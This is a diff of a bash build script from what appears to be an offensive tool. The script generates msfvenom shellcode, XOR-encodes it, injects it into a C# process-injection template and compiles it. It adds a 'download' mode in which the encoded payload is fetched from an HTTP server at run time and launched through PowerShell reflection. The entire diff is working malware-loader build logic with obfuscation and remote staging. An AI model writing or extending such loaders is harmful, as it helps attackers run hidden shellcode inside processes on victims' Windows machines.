@@ -44,7 +44,15 @@ compile_injection() {
         target_build_dir="build"
     fi
     local payload_name=""
-    if [[ $InjectionMethod != "DllInjection" ]]; then
+    if [[ $InjectionMethod == "DllInjection" ]] || [[ $InjectionPayloadType == "download" ]]; then
+        echo "DllInjection method selected"
+        if [[ ! -z $encoded_payload_output ]]; then
+            payload_name=$encoded_payload_output
+            payload_name=$(echo $payload_name | sed 's/^\.\///g')
+        fi
+        sed -i -E 's/\{payload\}//g' $injection_src_dir/Program.cs
+        sed -i -E 's/injector\.Inject\(payload\);//g' $injection_src_dir/Program.cs
+    else
         echo "Going to inject payload into $InjectionProcessName using method $InjectionMethod"
         payload=$(cat $encoded_payload_output)
         payload=$(escape_sed "$payload")
@@ -53,10 +61,6 @@ compile_injection() {
         echo  "s/\{payload\}/$payload/g" > temp.sed
         sed -i -E -f temp.sed $injection_src_dir/Program.cs
         echo "Payload injected successfully"
-    else
-        echo "DllInjection method selected"
-        sed -i -E 's/\{payload\}//g' $injection_src_dir/Program.cs
-        sed -i -E 's/injector\.Inject\(payload\);//g' $injection_src_dir/Program.cs
     fi
     local InjectionDownloadUrl="http://$http_ip:$http_port/$payload_name"
     echo "Injection Method: $InjectionMethod"
@@ -81,17 +85,33 @@ compile_injection() {
 }
 
 create_injection_payload_shellcode() {
-    prepare_msfvenom
-    local payload_format=csharp
-    local payload_output="shellcode.cs"
-    if [[ ! -z $dotnet_target_platform ]] && [[ $dotnet_target_platform == "x86" ]]; then
-        payload_format=csharp_x86
+
+    if [[ ! -z $InjectionPayloadType ]] && [[ $InjectionPayloadType == "download" ]]; then
+        create_injection_payload_download
+    else
+        create_injection_payload_shellcode_embedded
     fi
-    generate_msfvenom_payload
+ }
+
+ create_injection_payload_shellcode_embedded() {
+    create_msfvenom_raw
     encode_msfvenom_xor_csharp
     compile_injection
     unzip -o "$target_build_dir"
+    run_windows_reflection_powershell "$target_build_dir/$dotnet_project_name.exe"    
+ }
+
+ create_injection_payload_download() {
+    
+    create_msfvenom_raw
+    local target_binary="$payload_output"
+    echo "Target binary: $target_binary"
+    encode_binary "$target_binary"
+    local InjectionPayloadType=download
+    compile_injection
+    unzip -o "$target_build_dir"
     run_windows_reflection_powershell "$target_build_dir/$dotnet_project_name.exe"
+
  }
 
 create_injection_payload_dll() {
